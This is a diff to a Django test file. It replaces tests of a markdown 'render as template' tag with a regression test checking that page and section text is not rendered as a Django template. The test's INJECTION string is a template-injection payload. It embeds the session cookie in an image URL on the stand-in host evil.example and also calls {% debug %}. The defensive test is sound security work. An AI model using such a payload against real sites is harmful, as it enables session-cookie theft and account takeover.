@@ -1,12 +1,11 @@
 import os
+import time
 from importlib import reload
 from unittest import mock
-from unittest.mock import Mock
 
 from contrib.testing import jpeg_upload
 from django.conf import settings
-from django.template import Context
-from django.template import TemplateSyntaxError
+from django.contrib.auth.models import User
 from django.test import Client
 from django.test import RequestFactory
 from django.test import TestCase
@@ -19,8 +18,6 @@ from members.models import Group
 from members.models import Member
 from members.models import RegistrationPassword
 from startpage import urls
-from startpage.templatetags.markdown_extras import render_as_template
-from startpage.templatetags.markdown_extras import RenderAsTemplateNode
 from startpage.views import handler500
 from startpage.views import redirect
 
@@ -325,30 +322,47 @@ class FAQWithEntriesViewTestCase(BasicTestCase):
         self.assertContains(response, "Wie alt müssen Kinder sein?")
 
 
-class MarkdownExtrasTestCase(TestCase):
-    def test_render_as_template_node_variable_does_not_exist(self):
-        node = RenderAsTemplateNode("nonexistent_var", "result")
-        context = Context({})
-        result = node.render(context)
-        self.assertEqual(result, "")
+class WebsiteTextIsNotATemplateTestCase(BasicTestCase):
+    """Page text is markdown and must never be rendered as a Django template (M8)."""
 
-    def test_render_as_template_no_arguments(self):
-        token = Mock()
-        token.contents = "render_as_template"
-        parser = Mock()
-        with self.assertRaises(TemplateSyntaxError):
-            render_as_template(parser, token)
+    INJECTION = (
+        "![leak](https://evil.example/?c={{ request.COOKIES.sessionid }})\n\n"
+        "{{ request.user.username }} {% debug %}"
+    )
 
-    def test_render_as_template_invalid_syntax(self):
-        token = Mock()
-        token.contents = 'render_as_template "content"'
-        parser = Mock()
-        with self.assertRaises(TemplateSyntaxError):
-            render_as_template(parser, token)
+    def setUp(self):
+        super().setUp()
+        self.user = User.objects.create_user(username="visitor", password="secret")
+        self.client.force_login(self.user)
+        session = self.client.session
+        # A fresh OIDC token, so ``SessionRefresh`` does not redirect to the provider.
+        session["oidc_id_token_expiration"] = time.time() + 3600
+        session.save()
+        self.session_key = session.session_key
 
-    def test_render_as_template_unquoted_argument(self):
-        token = Mock()
-        token.contents = "render_as_template content as result"
-        parser = Mock()
-        with self.assertRaises(TemplateSyntaxError):
-            render_as_template(parser, token)
+    def assert_not_rendered(self, response):
+        self.assertEqual(response.status_code, 200)
+        content = response.content.decode()
+        self.assertNotIn(self.session_key, content)
+        self.assertNotIn("sql_queries", content)
+        # The template syntax is shown as the text the editor wrote.
+        self.assertIn("{{ request.user.username }} {% debug %}", content)
+
+    def test_post_text_is_not_rendered_as_template(self):
+        Post.objects.filter(urlname="staff").update(website_text=self.INJECTION)
+        response = self.client.get(reverse("startpage:post", args=("orga", "staff")))
+        self.assert_not_rendered(response)
+
+    def test_section_text_is_not_rendered_as_template(self):
+        Section.objects.filter(urlname="orga").update(website_text=self.INJECTION)
+        response = self.client.get(reverse("startpage:section", args=("orga",)))
+        self.assert_not_rendered(response)
+
+    def test_markdown_is_still_rendered(self):
+        Post.objects.filter(urlname="staff").update(
+            website_text="## Our staff\n\nMeet **Peter** at [the hut](https://example.com/hut)."
+        )
+        response = self.client.get(reverse("startpage:post", args=("orga", "staff")))
+        self.assertContains(response, "<h2>Our staff</h2>", html=True)
+        self.assertContains(response, "<strong>Peter</strong>", html=True)
+        self.assertContains(response, '<a href="https://example.com/hut">the hut</a>', html=True)
